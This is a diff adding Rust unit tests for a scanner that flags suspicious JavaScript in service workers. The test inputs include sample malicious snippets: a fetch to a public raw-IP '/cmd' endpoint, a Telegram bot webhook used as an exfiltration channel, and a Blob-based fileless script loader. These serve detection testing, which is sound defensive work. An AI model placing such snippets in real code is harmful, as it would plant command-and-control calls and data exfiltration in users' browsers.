@@ -269,3 +269,44 @@ pub fn run_signature_rules(script_url: &str, code: &str, stage: &str) -> Vec<Sca
 
     findings
 }
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn ignores_private_and_loopback_ipv4_but_flags_public_ipv4() {
+        let private_code = r#"
+            fetch("http://127.0.0.1:8080/api");
+            fetch("http://10.0.0.5/api");
+            fetch("http://192.168.1.10/api");
+            fetch("http://172.16.0.1/api");
+        "#;
+        let private_findings = run_signature_rules("https://app.example/sw.js", private_code, "raw");
+        assert!(!private_findings
+            .iter()
+            .any(|f| f.rule_id == "rule-raw-ip-c2-endpoint"));
+
+        let public_code = r#"fetch("http://198.51.100.42:8443/cmd");"#;
+        let public_findings = run_signature_rules("https://app.example/sw.js", public_code, "raw");
+        assert!(public_findings
+            .iter()
+            .any(|f| f.rule_id == "rule-raw-ip-c2-endpoint"));
+    }
+
+    #[test]
+    fn detects_exfil_webhooks_and_fileless_blob_loaders() {
+        let code = r#"
+            fetch("https://api.telegram.org/bot123456789:ABCDEFGHIJKLMNOPQRSTUVWXYZ12345/sendMessage");
+            const b = new Blob(["importScripts('x')"], { type: "application/javascript" });
+            importScripts(URL.createObjectURL(b));
+        "#;
+        let findings = run_signature_rules("https://app.example/sw.js", code, "raw");
+        assert!(findings
+            .iter()
+            .any(|f| f.rule_id == "rule-exfil-webhook-endpoint"));
+        assert!(findings
+            .iter()
+            .any(|f| f.rule_id == "rule-fileless-blob-loader"));
+    }
+}
